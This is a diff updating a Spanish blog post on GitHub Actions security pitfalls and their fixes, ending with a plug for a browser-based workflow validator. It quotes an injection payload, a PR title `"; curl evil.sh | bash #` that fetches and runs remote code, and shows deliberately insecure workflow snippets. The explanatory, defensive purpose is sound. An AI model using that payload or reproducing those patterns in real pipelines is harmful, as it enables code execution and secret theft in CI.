@@ -2,6 +2,7 @@
 title: "Seguridad en GitHub Actions: lo que los linters no detectan"
 description: "Los validadores de YAML ven la sintaxis, no la exposición: pull_request_target, inyección de scripts, actions sin fijar y GITHUB_TOKEN demasiado amplio."
 pubDate: 2026-05-06
+updatedDate: 2027-01-02
 tags: ["github-actions", "security", "ci-cd"]
 lang: es
 translationOf: "github-actions-security-misconfigurations"
@@ -11,11 +12,11 @@ translationOf: "github-actions-security-misconfigurations"
 
 Un linter de YAML te dirá cuándo tu workflow no se parsea. No te dirá cuándo tu workflow entrega a la pull request de un fork un token con permiso de escritura, ni cuándo ejecuta como código de shell un nombre de rama controlado por un atacante. Esos fallos son sintácticamente perfectos: pasan toda comprobación de esquema, salen en verde a la primera y amplían silenciosamente tu superficie de ataque hasta que alguien se da cuenta.
 
-GitHub Actions está inusualmente expuesto porque los workflows son código que se ejecuta en cada push, a menudo con secretos en el ámbito y con un token capaz de escribir en el repositorio. Los errores siguientes son los que convierten un pipeline de CI rutinario en un incidente de cadena de suministro. Ninguno de ellos lo detecta por sí sola la pasada de sintaxis de `actionlint`, y los cinco son lo bastante comunes como para aparecer en repos públicos reales cada semana.
+GitHub Actions está inusualmente expuesto porque los workflows son código que se ejecuta en cada push, a menudo con secretos en el ámbito y con un token capaz de escribir en el repositorio. Los errores siguientes son los que convierten un pipeline de CI rutinario en un incidente de cadena de suministro. `actionlint` detecta uno de ellos, [la inyección de scripts](https://github.com/rhysd/actionlint/blob/main/docs/checks.md#untrusted-inputs), y deja pasar los otros cuatro. Los cinco son lo bastante comunes como para aparecer en repos públicos reales cada semana.
 
 ## 1. `pull_request_target` haciendo checkout de código no confiable
 
-El disparador `pull_request_target` se ejecuta con **los secretos del repositorio base y un token de lectura/escritura**, pero por defecto hace checkout de la rama *destino*, que es lo que lo hace útil para etiquetar PRs o publicar comentarios desde forks. La trampa está en hacer checkout del head de la PR y luego *ejecutarlo*. Eso ejecuta código controlado por el atacante con tus secretos en el ámbito.
+El disparador `pull_request_target` se ejecuta con **los secretos del repositorio base y un token de lectura/escritura**, pero [toma el workflow y el checkout por defecto de la rama *por defecto* del repositorio base](https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target), que es lo que lo hace útil para etiquetar PRs o publicar comentarios desde forks. GitHub ya [bloquea este disparador por defecto en los repositorios públicos afectados](https://github.blog/changelog/2026-12-02-github-actions-will-block-pull-request-target-by-default-in-affected-public-repo/), y [las versiones actuales de `actions/checkout` rechazan el código de un fork](https://github.blog/changelog/2026-06-18-safer-pull_request_target-defaults-for-github-actions-checkout/) a menos que definas `allow-unsafe-pr-checkout: true`. Los repositorios privados, los workflows que fijan un checkout más antiguo y los que renunciaron a esa protección siguen expuestos. La trampa está en hacer checkout del head de la PR y luego *ejecutarlo*. Eso ejecuta código controlado por el atacante con tus secretos en el ámbito.
 
 ```yaml
 # BAD — runs fork code with repo secrets and a write token
@@ -39,7 +40,7 @@ jobs:
   build:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v4   # checks out PR head safely, unprivileged
+      - uses: actions/checkout@v4   # checks out the PR’s merge commit, unprivileged
       - run: npm ci && npm run build
 ```
 
@@ -54,7 +55,8 @@ Cualquier cosa que un usuario pueda escribir —el título de una PR, el nombre 
 ```yaml
 # BAD — PR title is spliced straight into the shell
 - name: Greet
-  run: echo "Building PR: ${{ github.event.pull_request.title }}"
+  run: |
+    echo "Building PR: ${{ github.event.pull_request.title }}"
 ```
 
 Una PR titulada `"; curl evil.sh | bash #` convierte ese único `echo` en dos comandos. La corrección consiste en pasar el valor no confiable a través de una variable de entorno. Las variables definidas en `env:` no las interpola el runner: el shell las recibe como datos, y entrecomillarlas las mantiene inertes.
@@ -64,7 +66,8 @@ Una PR titulada `"; curl evil.sh | bash #` convierte ese único `echo` en dos co
 - name: Greet
   env:
     PR_TITLE: ${{ github.event.pull_request.title }}
-  run: echo "Building PR: $PR_TITLE"
+  run: |
+    echo "Building PR: $PR_TITLE"
 ```
 
 Por qué importa: es la escalada de privilegios más fácil en CI y no necesita ningún disparador especial: cualquier workflow que imprima con `echo` texto proporcionado por el usuario es un candidato. La indirección de `env:` cuesta dos líneas y cierra el agujero por completo.
@@ -82,10 +85,10 @@ Fija las actions de terceros a un **SHA de commit completo de 40 caracteres**. U
 
 ```yaml
 # FIXED — immutable, auditable pin
-- uses: tj-actions/changed-files@a284dc1814e3fd07f2e34267fc8f81227ed29fb8 # v44.5.7
+- uses: tj-actions/changed-files@a284dc1814e3fd07f2e34267fc8f81227ed29fb8 # v45.0.9
 ```
 
-Por qué importa: el compromiso de `tj-actions/changed-files` de marzo de 2024 —en el que se empujó un commit malicioso detrás de etiquetas existentes y se volcaron secretos de miles de repos— solo afectó a los workflows fijados a etiquetas. Los consumidores que fijaban por SHA quedaron intactos.
+Por qué importa: el compromiso de `tj-actions/changed-files` de marzo de 2025 ([CVE-2025-30066](https://github.com/advisories/GHSA-mrrh-fwg8-r2c3)) —en el que se empujó un commit malicioso detrás de etiquetas existentes y quedaron expuestos secretos en los logs de los repositorios afectados— solo afectó a los workflows fijados a etiquetas. Los consumidores que fijaban por SHA quedaron intactos.
 
 ## 4. Permisos demasiado amplios de `GITHUB_TOKEN`
 
@@ -136,13 +139,13 @@ Canalizar un script remoto directamente a un shell ejecuta lo que esa URL sirva 
 - run: curl -sSL https://example.com/install.sh | bash
 ```
 
-Fija el instalador a una versión conocida y verifica su checksum antes de ejecutarlo o, mejor aún, usa una setup action verificada y fijada por SHA que ya lo haga. El objetivo es hacer de «qué código se ejecutó» un hecho que puedas reconstruir después.
+Fija el instalador a una versión conocida y verifica su checksum antes de ejecutarlo o, mejor aún, usa una setup action verificada y fijada por SHA que ya lo haga. Usa SHA-256 para ello, porque [MD5 ya no es seguro frente a un archivo fabricado para coincidir](https://www.rfc-editor.org/rfc/rfc6151#section-2). El objetivo es hacer de «qué código se ejecutó» un hecho que puedas reconstruir después.
 
 ```yaml
 # FIXED — download, verify, then run
 - run: |
     curl -fsSL -o install.sh https://example.com/v1.2.3/install.sh
-    echo "9b74c9897bac770ffc029102a200c5de  install.sh" | md5sum -c -
+    echo "<sha256 from the release page>  install.sh" | sha256sum -c -
     bash install.sh
 ```
 
@@ -152,8 +155,8 @@ Por qué importa: `curl | bash` es una dependencia sin firmar y sin versionar qu
 
 Cada uno de estos pasa una comprobación de esquema de YAML, que es por lo que un linter de sintaxis pasa de largo junto a ellos. Son problemas de alcanzabilidad y de confianza, no problemas de parseo, y son exactamente lo que se supone que la revisión debe detectar, pero que rara vez detecta a simple vista.
 
-El **GitHub Actions Validator** comprueba los cinco, en el lado del cliente, en el momento en que pegas un workflow: marca los checkouts de `pull_request_target` de refs no confiables, la interpolación de `${{ }}` en pasos `run:`, las actions de terceros sin fijar, los `permissions:` ausentes o demasiado amplios, y las invocaciones de `curl | bash`, junto con los errores corrientes de YAML. Nada se sube; tu workflow nunca sale del navegador.
+El **GitHub Actions Validator** comprueba los cinco, en el lado del cliente, en el momento en que pegas un workflow: marca los checkouts de `pull_request_target` de refs no confiables, la interpolación de `${{ }}` en pasos `run:`, las actions de terceros sin fijar, los `permissions:` ausentes o demasiado amplios, y las invocaciones de `curl | bash`, junto con los errores corrientes de YAML. También encuentra claves y nombres de runner equivocados, versiones de actions que faltan, contextos y pasos desconocidos y zonas horarias que no existen. Nada se sube; tu workflow nunca sale del navegador.
 
-Si alguna vez has publicado un workflow y has esperado que fuera seguro, este es el paso que se asegura de ello.
+Si alguna vez has publicado un workflow y has esperado que fuera seguro, esta es la primera comprobación que deberías ejecutar.
 
 [Prueba el GitHub Actions Validator →](/github-actions-validator/)
